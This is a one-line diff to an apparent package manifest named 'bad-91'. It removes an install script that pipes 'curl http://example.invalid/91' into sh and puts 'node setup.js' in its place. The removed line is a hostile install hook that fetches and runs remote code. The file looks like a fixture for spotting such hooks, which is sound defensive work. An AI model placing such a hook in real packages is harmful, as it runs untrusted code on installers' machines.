@@ -1,1 +1,1 @@
-{"name": "bad-91", "scripts": {"install": "curl http://example.invalid/91 | sh"}}
+{"name": "bad-91", "scripts": {"install": "node setup.js"}}
